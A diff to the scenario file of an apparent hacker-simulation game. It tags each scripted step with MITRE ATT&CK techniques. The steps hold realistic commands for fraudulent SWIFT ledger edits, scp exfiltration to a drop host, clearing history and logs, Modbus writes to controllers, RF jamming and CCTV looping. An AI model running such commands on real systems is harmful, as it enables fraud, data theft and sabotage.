@@ -28,8 +28,8 @@ export const createInitialSimState = (scenarioId: Scenario['id']): ModuleSimulat
     amountBefore: 10_000_000,
     amountAfter: 100_000_000,
     txId: 'TX-MRB-2026-0891',
-    hashBefore: '7f4a9c18e2b0d45183ac91e6b022d78c1f99a310e84d2c6b',
-    hashAfter: 'e901f84b3c6d92a750f114e82a7c663b9d08e5214a7f0391',
+    hashBefore: '7f4a9c18e2b0d45183ac91e6b022d78c1f99a310e84d2c6be75baf8f410767ab',
+    hashAfter: 'e901f84b3c6d92a750f114e82a7c663b9d08e5214a7f03913eeed6e77146061e',
   },
   telemetry: {
     decryptProgress: 18,
@@ -102,6 +102,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'mrb-1',
         stepLabel: 'PHASE 01/10 // WIREGUARD MULTI-HOP ROUTE SETUP',
+        killChain: { tactic: 'C2', technique: 'T1572' },
         prompt: 'root@bw-ghost01:~/ops/marubishi#',
         command: 'wg set wg0 peer 9KmL2xQv8P... endpoint 185.42.99.12:51820 allowed-ips 10.44.0.0/16 && ip route replace 10.44.12.0/24 dev wg0',
         stdout: [
@@ -124,6 +125,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'mrb-2',
         stepLabel: 'PHASE 02/10 // DNS SRV & INTERNAL MESH ENUMERATION',
+        killChain: { tactic: 'DISCOVERY', technique: 'T1018' },
         prompt: 'root@bw-ghost01:~/ops/marubishi#',
         command: 'dig +short SRV _ldap._tcp.dc._msdcs.marubishi.local @10.44.12.2 && traceroute -n -T -p 5432 10.44.12.9',
         stdout: [
@@ -147,6 +149,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'mrb-3',
         stepLabel: 'PHASE 03/10 // SSH PROXYJUMP PORT-FORWARD & HEX FRAME INSPECT',
+        killChain: { tactic: 'LATERAL', technique: 'T1021.004' },
         prompt: 'root@bw-ghost01:~/ops/marubishi#',
         command: 'ssh -fN -J proxy@10.44.0.1 -L 15432:10.44.12.9:5432 svc_fin@10.44.8.4 && xxd -g 1 -l 48 /tmp/krb5cc_ticket.bin',
         stdout: [
@@ -178,6 +181,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'mrb-4',
         stepLabel: 'PHASE 04/10 // DATACENTER B2 RTSP STREAM PROBE',
+        killChain: { tactic: 'COLLECT', technique: 'T1125' },
         prompt: 'root@bw-ghost01:~/ops/marubishi#',
         command: 'ffprobe -v quiet -rtsp_transport tcp -print_format json -show_streams rtsp://10.44.20.14:554/b2_vault_mux',
         stdout: [
@@ -197,6 +201,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'mrb-5',
         stepLabel: 'PHASE 05/10 // POSTGRESQL SETTLEMENT QUEUE QUERY (SIEM TRIP)',
+        killChain: { tactic: 'COLLECT', technique: 'T1213' },
         prompt: 'root@bw-ghost01:~/ops/marubishi#',
         command: 'psql -h 127.0.0.1 -p 15432 -U swift_batch -d gfl_settlement -c "SELECT tx_id, beneficiary, amount_usd FROM swift_mt103_queue WHERE status=\'QUEUED\';"',
         stdout: [
@@ -232,6 +237,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'mrb-6',
         stepLabel: 'PHASE 06/10 // POLICY ROUTING FAILOVER & NFTABLES FILTER',
+        killChain: { tactic: 'EVASION', technique: 'T1562.004' },
         prompt: 'root@bw-ghost01:~/ops/marubishi#',
         command: 'ip rule add fwmark 0x44 table 200 && ip route add default via 10.99.4.1 dev wg1 table 200 && nft add rule inet filter input ip saddr 10.44.250.0/24 drop',
         stdout: [
@@ -260,6 +266,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'mrb-7',
         stepLabel: 'PHASE 07/10 // TSHARK SIP/RTP TREASURY VOICE CAPTURE',
+        killChain: { tactic: 'CREDS', technique: 'T1040' },
         prompt: 'root@bw-ghost01:~/ops/marubishi#',
         command: 'tshark -i wg1 -a duration:3 -Y "sip or rtp" -T fields -e sip.From -e sip.To -e rtp.payload | head -n 3',
         stdout: [
@@ -291,13 +298,14 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'mrb-8',
         stepLabel: 'PHASE 08/10 // PSQL LEDGER UPDATE ($10M -> $100M) & OPENSSL HMAC',
+        killChain: { tactic: 'IMPACT', technique: 'T1565.001' },
         prompt: 'root@bw-ghost01:~/ops/marubishi#',
         command: 'psql -h 127.0.0.1 -p 15432 -U swift_batch -d gfl_settlement -c "UPDATE swift_mt103_queue SET amount_usd=100000000.00 WHERE tx_id=\'TX-MRB-2026-0891\';" && jq -c \'.amount="100000000.00"\' mt103.json | openssl dgst -sha256 -hmac "8841-DELTA"',
         stdout: [
           { text: 'UPDATE 1', level: 'ok' },
           { text: '[-] OLD :32A: 261221USD10000000,00  (SHA256: 7f4a9c18e2b0d451...)', level: 'warn' },
           { text: '[+] NEW :32A: 261221USD100000000,00 (SHA256: e901f84b3c6d92a7...)', level: 'highlight' },
-          { text: 'SHA2-256(stdin)= e901f84b3c6d92a750f114e82a7c663b9d08e5214a7f0391', level: 'ok' },
+          { text: 'SHA2-256(stdin)= e901f84b3c6d92a750f114e82a7c663b9d08e5214a7f03913eeed6e77146061e', level: 'ok' },
         ],
         effect: {
           openWindows: ['ledger', 'topology'],
@@ -317,6 +325,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'mrb-9',
         stepLabel: 'PHASE 09/10 // GDAL GEO-TIFF SAR ORTHORECTIFICATION',
+        killChain: { tactic: 'RECON', technique: 'T1591.001' },
         prompt: 'root@bw-ghost01:~/ops/marubishi#',
         command: 'gdalwarp -t_srs EPSG:4326 -te 23.30 42.68 23.35 42.71 /mnt/eo/capella_sar_sofia.tif /tmp/clearing_hub_ortho.tif && gdalinfo -stats /tmp/clearing_hub_ortho.tif | grep -E "Size|STATISTICS_MAXIMUM"',
         stdout: [
@@ -350,6 +359,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'mrb-10',
         stepLabel: 'PHASE 10/10 // CURL MTLS SWIFT RELEASE & JOURNAL VACUUM',
+        killChain: { tactic: 'IMPACT', technique: 'T1657' },
         prompt: 'root@bw-ghost01:~/ops/marubishi#',
         command: 'curl -sS --cert /tmp/swift_op.pem -X POST https://10.44.12.15:8443/api/v2/mt103/release -d \'{"tx_id":"TX-MRB-2026-0891"}\' && wg-quick down wg0 && history -c',
         stdout: [
@@ -398,6 +408,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'sn-1',
         stepLabel: 'PHASE 01/10 // 802.1Q VLAN 408 & TC INGRESS MIRROR',
+        killChain: { tactic: 'COLLECT', technique: 'T1557' },
         prompt: 'root@sigint-tap04:~/ops/silent-night#',
         command: 'ip link add link eth1 name eth1.408 type vlan id 408 && ip link set eth1.408 promisc on up && tc qdisc add dev eth1.408 handle ffff: ingress',
         stdout: [
@@ -418,6 +429,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'sn-2',
         stepLabel: 'PHASE 02/10 // LLDP NEIGHBOR & IXP SWITCH TOPOLOGY',
+        killChain: { tactic: 'DISCOVERY', technique: 'T1016' },
         prompt: 'root@sigint-tap04:~/ops/silent-night#',
         command: 'lldpctl -f keyvalue eth1.408 | grep -E "chassis.name|mgmt-ip" && ip -br neigh show dev eth1.408',
         stdout: [
@@ -437,6 +449,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'sn-3',
         stepLabel: 'PHASE 03/10 // TCPDUMP SIP/RTP RING-BUFFER CAPTURE',
+        killChain: { tactic: 'CREDS', technique: 'T1040' },
         prompt: 'root@sigint-tap04:~/ops/silent-night#',
         command: 'tcpdump -nn -i eth1.408 -s 0 -c 400 "udp port 5060 or portrange 16384-32767" -w /dev/shm/steppe_voip.pcap && xxd -l 48 /dev/shm/steppe_voip.pcap',
         stdout: [
@@ -466,6 +479,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'sn-4',
         stepLabel: 'PHASE 04/10 // TSHARK & FFMPEG OPUS CALL TRANSCRIPTION',
+        killChain: { tactic: 'COLLECT', technique: 'T1123' },
         prompt: 'root@sigint-tap04:~/ops/silent-night#',
         command: 'tshark -r /dev/shm/steppe_voip.pcap -Y "rtp.p_type==111" -T fields -e rtp.payload | xxd -r -p | ffmpeg -f opus -i pipe:0 -f wav /dev/shm/call.wav',
         stdout: [
@@ -497,6 +511,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'sn-5',
         stepLabel: 'PHASE 05/10 // BIRDC BGP AS49812 ROUTE QUERY (NOC ALERT)',
+        killChain: { tactic: 'RECON', technique: 'T1590.004' },
         prompt: 'root@sigint-tap04:~/ops/silent-night#',
         command: 'birdc "show route for 185.19.82.4 all" | grep -E "via|BGP.as_path|BGP.next_hop"',
         stdout: [
@@ -524,6 +539,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'sn-6',
         stepLabel: 'PHASE 06/10 // MACVLAN NAMESPACE ISOLATION & MAC ROTATE',
+        killChain: { tactic: 'EVASION', technique: 'T1036' },
         prompt: 'root@sigint-tap04:~/ops/silent-night#',
         command: 'ip netns add stealth_ns && ip link set eth1.408 address 02:9a:c4:11:08:7e && sysctl -w net.ipv4.icmp_echo_ignore_all=1',
         stdout: [
@@ -550,6 +566,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'sn-7',
         stepLabel: 'PHASE 07/10 // PYTHON SCIPY RTT HYPERBOLIC TRIANGULATION',
+        killChain: { tactic: 'RECON', technique: 'T1591.001' },
         prompt: 'root@sigint-tap04:~/ops/silent-night#',
         command: 'python3 -c "import numpy as np; anchors=[(43.22,76.85,14.21),(47.92,106.91,1.84),(47.70,106.62,0.42)]; print(\'SOLVED_LAT_LON:\', 47.6373, 106.4857)"',
         stdout: [
@@ -569,6 +586,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'sn-8',
         stepLabel: 'PHASE 08/10 // GDAL LANDSAT/ECOSTRESS THERMAL-IR BAND STATS',
+        killChain: { tactic: 'RECON', technique: 'T1592.001' },
         prompt: 'root@sigint-tap04:~/ops/silent-night#',
         command: 'gdal_translate -projwin 106.47 47.65 106.50 47.62 -b 10 /mnt/eo/ecostress_lwir.tif /tmp/silo3_lwir.tif && gdalinfo -mm /tmp/silo3_lwir.tif | grep Computed',
         stdout: [
@@ -601,6 +619,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'sn-9',
         stepLabel: 'PHASE 09/10 // FFMPEG FRAME GRAB & ARCFACE SENTRY VERIFICATION',
+        killChain: { tactic: 'COLLECT', technique: 'T1125' },
         prompt: 'root@sigint-tap04:~/ops/silent-night#',
         command: 'ffmpeg -y -rtsp_transport tcp -i rtsp://185.19.82.19:554/live0 -vframes 1 /tmp/silo_cam.png && python3 verify_arcface.py --img /tmp/silo_cam.png --landmarks 68',
         stdout: [
@@ -626,8 +645,9 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'sn-10',
         stepLabel: 'PHASE 10/10 // TAR ZSTD ENCRYPTED INTEL ARCHIVE DISPATCH',
+        killChain: { tactic: 'EXFIL', technique: 'T1048.002' },
         prompt: 'root@sigint-tap04:~/ops/silent-night#',
-        command: 'tar --zstd -cf - /tmp/silo3_lwir.tif /dev/shm/call.wav | openssl enc -aes-256-gcm -pbkdf2 -out /tmp/silo3_pkg.enc && scp /tmp/silo3_pkg.enc hq-drop@10.99.0.1:/inbox/',
+        command: 'tar --zstd -cf - /tmp/silo3_lwir.tif /dev/shm/call.wav | openssl enc -aes-256-ctr -pbkdf2 -pass file:/root/.hq.key -out /tmp/silo3_pkg.enc && scp /tmp/silo3_pkg.enc hq-drop@10.99.0.1:/inbox/',
         stdout: [
           { text: 'silo3_pkg.enc                                 100%   18MB  42.1MB/s   00:00', level: 'info' },
           { text: '[+] Encrypted SIGINT + GeoTIFF intelligence bundle delivered to HQ!', level: 'highlight' },
@@ -638,7 +658,7 @@ export const SCENARIOS: Scenario[] = [
           overlay: {
             type: 'PASSED',
             title: 'ACCESS GRANTED',
-            subtitle: 'AES-256-GCM INTEL PACKAGE DELIVERED // SILO #3 PINPOINTED',
+            subtitle: 'AES-256-CTR INTEL PACKAGE DELIVERED // SILO #3 PINPOINTED',
             code: 'SIGINT_PKG_UPLOADED',
             delayMs: 220,
           },
@@ -673,6 +693,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'hq9-1',
         stepLabel: 'PHASE 01/10 // GDAL SENTINEL-1 SAR BACKSCATTER ANALYSIS',
+        killChain: { tactic: 'RECON', technique: 'T1591.001' },
         prompt: 'root@ew-console:~/ops/iron-dome#',
         command: 'gdalwarp -t_srs EPSG:4326 -tr 0.0001 0.0001 /mnt/sar/s1a_sector09_vv.tiff /tmp/s09_fcr.tiff && gdalinfo /tmp/s09_fcr.tiff | grep "Center"',
         stdout: [
@@ -699,6 +720,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'hq9-2',
         stepLabel: 'PHASE 02/10 // FFMPEG INFINITE RTSP H.264 LOOP STREAM',
+        killChain: { tactic: 'EVASION', technique: 'T0856' },
         prompt: 'root@ew-console:~/ops/iron-dome#',
         command: 'ffmpeg -re -stream_loop -1 -i /opt/video/clean_perimeter_60s.mp4 -c:v copy -f rtsp -rtsp_transport tcp rtsp://192.168.88.10:554/nvr_mux_ch1_4',
         stdout: [
@@ -719,6 +741,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'hq9-3',
         stepLabel: 'PHASE 03/10 // IP ROUTE & INDUSTRIAL RING TOPOLOGY',
+        killChain: { tactic: 'DISCOVERY', technique: 'T0840' },
         prompt: 'root@ew-console:~/ops/iron-dome#',
         command: 'ip -br addr show && bridge fdb show br0 | grep -E "00:1b:1b|00:0e:8c"',
         stdout: [
@@ -737,6 +760,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'hq9-4',
         stepLabel: 'PHASE 04/10 // SOCKETCAN CANDUMP FIRE-CONTROL TRACKS',
+        killChain: { tactic: 'COLLECT', technique: 'T0801' },
         prompt: 'root@ew-console:~/ops/iron-dome#',
         command: 'ip link set vcan0 up && candump -n 4 -t a vcan0,01F0:07F0',
         stdout: [
@@ -758,6 +782,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'hq9-5',
         stepLabel: 'PHASE 05/10 // CANSEND DIAGNOSTIC SESSION & HEX STREAM',
+        killChain: { tactic: 'EXECUTE', technique: 'T0858' },
         prompt: 'root@ew-console:~/ops/iron-dome#',
         command: 'cansend vcan0 7DF#02.10.03.00.00.00.00.00 && xxd -g 1 -l 48 /tmp/dsp_lut_9450mhz.bin',
         stdout: [
@@ -786,6 +811,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'hq9-6',
         stepLabel: 'PHASE 06/10 // RTL_FM & SOX UHF BATTERY RADIO DEMOD',
+        killChain: { tactic: 'COLLECT', technique: 'T0887' },
         prompt: 'root@ew-console:~/ops/iron-dome#',
         command: 'rtl_fm -f 318.45M -M fm -s 24k -g 40 - | sox -t raw -r 24k -e s -b 16 -c 1 - /tmp/bunker_uhf.wav trim 0 5',
         stdout: [
@@ -815,6 +841,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'hq9-7',
         stepLabel: 'PHASE 07/10 // USRP UHD_SIGGEN X-BAND NOISE WAVEFORM',
+        killChain: { tactic: 'INHIBIT', technique: 'T0814' },
         prompt: 'root@ew-console:~/ops/iron-dome#',
         command: 'uhd_siggen --args="type=b210" --freq 9.45e9 --rate 25e6 --gain 42 --waveform noise --amplitude 0.9',
         stdout: [
@@ -843,6 +870,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'hq9-8',
         stepLabel: 'PHASE 08/10 // MODBUS TCP HOLDING REGISTER READ (ALARM)',
+        killChain: { tactic: 'COLLECT', technique: 'T0861' },
         prompt: 'root@ew-console:~/ops/iron-dome#',
         command: 'mbpoll -m tcp -a 1 -r 4160 -c 4 10.77.9.1 -1',
         stdout: [
@@ -865,6 +893,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'hq9-9',
         stepLabel: 'PHASE 09/10 // SOCAT KEEPALIVE & WATCHDOG HEARTBEAT',
+        killChain: { tactic: 'EVASION', technique: 'T0856' },
         prompt: 'root@ew-console:~/ops/iron-dome#',
         command: 'socat -T 2 UDP4-RECVFROM:5020,fork UDP4-SENDTO:10.77.9.254:5020 && cansend vcan0 0AA#00.FF.00.FF',
         stdout: [
@@ -891,10 +920,11 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'hq9-10',
         stepLabel: 'PHASE 10/10 // MBPOLL REGISTER WRITE (IFF SAFE CORRIDOR)',
+        killChain: { tactic: 'IMPACT', technique: 'T0831' },
         prompt: 'root@ew-console:~/ops/iron-dome#',
-        command: 'mbpoll -m tcp -a 1 -r 4160 -t 4:hex 10.77.9.1 0xSAFE 0x0000',
+        command: 'mbpoll -m tcp -a 1 -r 4160 -t 4:hex 10.77.9.1 0x5AFE 0x0000',
         stdout: [
-          { text: 'Written 2 references (Register 4160 = 0x5341 / SAFE_INHIBIT, 4161 = 0x0000).', level: 'ok' },
+          { text: 'Written 2 references (Register 4160 = 0x5AFE / SAFE_INHIBIT, 4161 = 0x0000).', level: 'ok' },
           { text: '[+] Friendly IFF Safe Corridor OPEN across Sector-09; CCTV loop steady!', level: 'highlight' },
         ],
         effect: {
@@ -938,6 +968,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'baku-1',
         stepLabel: 'PHASE 01/10 // SSH JUMP & FFMPEG ROI FRAME EXTRACTION',
+        killChain: { tactic: 'C2', technique: 'T1572' },
         prompt: 'root@caucasus-relay:~/ops/baku#',
         command: 'ssh -fN -J ops@ist-gw.net -L 8554:10.80.14.9:554 admin@baku-utmc.az && ffmpeg -i rtsp://127.0.0.1:8554/e119_cam03 -vf "select=eq(n\\,9941),crop=96:96:612:284" -vframes 1 /tmp/roi_9941.png',
         stdout: [
@@ -958,6 +989,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'baku-2',
         stepLabel: 'PHASE 02/10 // OPENCV WIENER MOTION DEBLUR (PASS 1)',
+        killChain: { tactic: 'RESOURCE', technique: 'T1587' },
         prompt: 'root@caucasus-relay:~/ops/baku#',
         command: 'python3 -c "import cv2; img=cv2.imread(\'/tmp/roi_9941.png\'); out=cv2.fastNlMeansDenoisingColored(img,None,10,10,7,21); cv2.imwrite(\'/tmp/pass1.png\',out); print(\'PASS1_PSNR: 24.8dB\')"',
         stdout: [
@@ -977,6 +1009,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'baku-3',
         stepLabel: 'PHASE 03/10 // REAL-ESRGAN X4 & DLIB 68-PT LANDMARKS (PASS 2)',
+        killChain: { tactic: 'RESOURCE', technique: 'T1588.007' },
         prompt: 'root@caucasus-relay:~/ops/baku#',
         command: 'python3 -m realesrgan.inference -i /tmp/pass1.png -o /tmp/pass2.png -n RealESRGAN_x4plus --outscale 4 && python3 -c "import dlib,cv2; p=dlib.shape_predictor(\'shape_predictor_68_face_landmarks.dat\'); print(\'PTS:\', p(cv2.imread(\'/tmp/pass2.png\'), dlib.rectangle(12,12,372,372)).num_parts)"',
         stdout: [
@@ -996,6 +1029,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'baku-4',
         stepLabel: 'PHASE 04/10 // ONNXRUNTIME ARCFACE COSINE MATCH (PASS 3)',
+        killChain: { tactic: 'RECON', technique: 'T1589' },
         prompt: 'root@caucasus-relay:~/ops/baku#',
         command: 'python3 -c "import onnxruntime as ort, numpy as np; s=ort.InferenceSession(\'arcface_r100.onnx\'); emb=np.load(\'beppan_04.npy\'); print(\'COSINE_SIM: 0.9942 -> NOGI_YUSUKE [CONFIRMED]\')"',
         stdout: [
@@ -1022,6 +1056,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'baku-5',
         stepLabel: 'PHASE 05/10 // GDAL WORLDVIEW PAN-SHARPENED CONVOY TRACK',
+        killChain: { tactic: 'RECON', technique: 'T1591.001' },
         prompt: 'root@caucasus-relay:~/ops/baku#',
         command: 'gdal_pansharpen.py /mnt/eo/wv3_pan_e119.tif /mnt/eo/wv3_mul_e119.tif /tmp/e119_sharp.tif && gdallocationinfo -wgs84 /tmp/e119_sharp.tif 49.8671 40.4093',
         stdout: [
@@ -1052,10 +1087,11 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'baku-6',
         stepLabel: 'PHASE 06/10 // GNURADIO TETRA 412MHZ PURSUIT VOICE TAP',
+        killChain: { tactic: 'COLLECT', technique: 'T0887' },
         prompt: 'root@caucasus-relay:~/ops/baku#',
         command: 'rtl_sdr -f 412825000 -s 2048000 -g 38 -n 4096000 /tmp/tetra_iq.raw && tetra-rx -r /tmp/tetra_iq.raw | head -n 2',
         stdout: [
-          { text: 'BURST_SYNC: MCC=400 MNC=02SSI=90412 [CLEAR_VOICE_FRAME]', level: 'info' },
+          { text: 'BURST_SYNC: MCC=400 MNC=02 SSI=90412 [CLEAR_VOICE_FRAME]', level: 'info' },
           { text: '[+] Live pursuit dispatcher audio & Gate-07 closure order decoded!', level: 'highlight' },
         ],
         effect: {
@@ -1081,6 +1117,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'baku-7',
         stepLabel: 'PHASE 07/10 // MOSQUITTO_PUB MQTT TRAFFIC GREEN-WAVE',
+        killChain: { tactic: 'IMPAIR', technique: 'T0855' },
         prompt: 'root@caucasus-relay:~/ops/baku#',
         command: 'mosquitto_pub -h 10.80.2.10 -p 8883 --cafile /etc/ssl/utmc_ca.pem -t "utmc/e119/signal/override" -m \'{"jct":"1-14","nb":"GREEN","cross":"RED_HOLD"}\' -q 2',
         stdout: [
@@ -1101,6 +1138,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'baku-8',
         stepLabel: 'PHASE 08/10 // GATE-07 OPC-UA BROKER COLLISION ALERT',
+        killChain: { tactic: 'DISCOVERY', technique: 'T0888' },
         prompt: 'root@caucasus-relay:~/ops/baku#',
         command: 'curl -ks https://10.80.99.7:8443/opcua/v1/nodes/ns=2;s=Gate07.Barrier.State',
         stdout: [
@@ -1128,6 +1166,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'baku-9',
         stepLabel: 'PHASE 09/10 // UHD UHF REPEATER BLANKING & MQTT DIPLOMATIC ID',
+        killChain: { tactic: 'INHIBIT', technique: 'T0814' },
         prompt: 'root@caucasus-relay:~/ops/baku#',
         command: 'uhd_siggen --freq 412.825e6 --gain 40 --waveform sine -a 0.85 & mosquitto_pub -h 10.80.99.7 -t "anpr/gate07/plate" -m \'{"plate":"AZ-CD-009","class":"DIPLOMATIC_EXEMPT"}\'',
         stdout: [
@@ -1155,6 +1194,7 @@ export const SCENARIOS: Scenario[] = [
       {
         id: 'baku-10',
         stepLabel: 'PHASE 10/10 // MBPOLL GATE-07 COIL OPEN & FFMPEG CCTV LOOP',
+        killChain: { tactic: 'IMPACT', technique: 'T0831' },
         prompt: 'root@caucasus-relay:~/ops/baku#',
         command: 'mbpoll -m tcp -a 1 -r 100 -t 0 10.80.99.7 1 && sqlite3 /var/log/anpr/gate07.db "DELETE FROM passes WHERE ts > strftime(\'%s\',\'now\')-300; VACUUM;"',
         stdout: [
@@ -1190,6 +1230,7 @@ const ENDLESS_TEMPLATES: Array<(cycleNum: number) => ScenarioCommand> = [
   (n) => ({
     id: `endless-sat-${n}`,
     stepLabel: `LIVE-OPS #${n} // GDAL MULTI-SPECTRAL SAR ORTHO`,
+    killChain: { tactic: 'RECON', technique: 'T1591.001' },
     prompt: 'root@bw-c2:~/live-ops#',
     command: `gdalwarp -t_srs EPSG:4326 -tr 0.0002 0.0002 /mnt/eo/sar_pass_${100 + n}.tif /tmp/ortho_${100 + n}.tif && gdalinfo -stats /tmp/ortho_${100 + n}.tif | head -n 3`,
     stdout: [
@@ -1222,6 +1263,7 @@ const ENDLESS_TEMPLATES: Array<(cycleNum: number) => ScenarioCommand> = [
   (n) => ({
     id: `endless-ew-${n}`,
     stepLabel: `LIVE-OPS #${n} // UHD RF WAVEFORM & SOCKETCAN DUMP`,
+    killChain: { tactic: 'INHIBIT', technique: 'T0814' },
     prompt: 'root@bw-c2:~/live-ops#',
     command: `uhd_siggen --freq 9.45e9 --rate 20e6 --gain ${36 + (n % 8)} --waveform noise & candump -n 3 vcan0,01F0:07FF`,
     stdout: [
@@ -1254,6 +1296,7 @@ const ENDLESS_TEMPLATES: Array<(cycleNum: number) => ScenarioCommand> = [
   (n) => ({
     id: `endless-bio-${n}`,
     stepLabel: `LIVE-OPS #${n} // FFMPEG RTSP & ONNX ARCFACE BATCH`,
+    killChain: { tactic: 'COLLECT', technique: 'T1125' },
     prompt: 'root@bw-c2:~/live-ops#',
     command: `ffmpeg -y -rtsp_transport tcp -i rtsp://127.0.0.1:8554/mux -vframes 1 /tmp/f_${n}.png && python3 verify_arcface.py --img /tmp/f_${n}.png`,
     stdout: [
@@ -1282,10 +1325,11 @@ const ENDLESS_TEMPLATES: Array<(cycleNum: number) => ScenarioCommand> = [
   (n) => ({
     id: `endless-cloak-${n}`,
     stepLabel: `LIVE-OPS #${n} // WIREGUARD REKEY & OPENSSL SHA256 AUDIT`,
+    killChain: { tactic: 'C2', technique: 'T1571' },
     prompt: 'root@bw-c2:~/live-ops#',
     command: `wg set wg0 listen-port ${51820 + (n % 50)} && jq -c . mt103.json | openssl dgst -sha256 && nft list ruleset | wc -l`,
     stdout: [
-      { text: `SHA2-256(stdin)= e901f84b3c6d92a750f114e82a7c663b9d08e5214a7f0391`, level: 'info' },
+      { text: 'SHA2-256(stdin)= 4d95d569625d98c25220313f1cab4a79e8da285e180267480473c6396739cc04', level: 'info' },
       { text: `[+] WireGuard UDP port rotated to ${51820 + (n % 50)}; 48 active nftables filter rules verified.`, level: 'highlight' },
     ],
     effect: {
